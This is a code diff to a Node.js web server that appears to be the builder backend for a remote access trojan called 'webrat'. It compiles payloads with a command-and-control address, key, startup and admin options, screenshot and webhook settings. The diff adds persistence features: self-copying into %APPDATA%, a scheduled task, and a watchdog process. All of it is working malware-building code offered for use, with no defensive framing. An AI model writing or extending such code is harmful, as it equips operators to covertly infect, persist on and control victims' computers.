@@ -661,6 +661,15 @@ const server = http.createServer(async (req, res) => {
     const startup = b.startup ? '1' : '0';
     const run = b.run ? '1' : '0';
 
+    const copy = b.copy ? '1' : '0';
+    const copyDir = String(b.copydir || '%APPDATA%').replace(/[^\w%\\.:/-]+/g, '').slice(0, 120) || '%APPDATA%';
+    const copyName = safeName(b.copyname) || 'webrat.exe';
+
+    const schtask = b.schtask ? '1' : '0';
+    const taskName = safeName(b.taskname) || 'webrat';
+    const wd = b.wd ? '1' : '0';
+    const wdName = safeName(b.wdname) || 'webrat_wd';
+
     let icon = null;
     const iconB64 = String(b.icon || '');
     if (iconB64) {
@@ -691,7 +700,10 @@ const server = http.createServer(async (req, res) => {
         `-X main.c2=${c2}`, `-X main.key=${KEY}`, `-X main.owner=${user.id}`,
         `-X main.tag=${tag}`, `-X main.build=${name}`,
         `-X main.admin=${admin}`, `-X main.startup=${startup}`, `-X main.run=${run}`,
-        `-X main.conn=${conn}`, `-X main.newconn=${newconn}`, `-X main.shot=${shot}`, `-X main.sys=${sys}`
+        `-X main.conn=${conn}`, `-X main.newconn=${newconn}`, `-X main.shot=${shot}`, `-X main.sys=${sys}`,
+        `-X main.copy=${copy}`, `-X main.copyDir=${copyDir}`, `-X main.copyName=${copyName}`,
+        `-X main.schtask=${schtask}`, `-X main.taskName=${taskName}`,
+        `-X main.wd=${wd}`, `-X main.wdName=${wdName}`
       ];
       if (webhook) flags.push(`-X main.webhook=${webhook}`);
 
@@ -736,7 +748,7 @@ const server = http.createServer(async (req, res) => {
   if (p === '/app/builder' && req.method === 'GET') {
     if (!user) return redirect(res, '/login');
     const rawTab = url.searchParams.get('tab');
-    const tab = ['auto', 'discord', 'build'].includes(rawTab) ? rawTab : 'auto';
+    const tab = ['auto', 'discord', 'misc', 'build'].includes(rawTab) ? rawTab : 'auto';
     return html(res, 200, pages.builderPage(user, tab));
   }
 
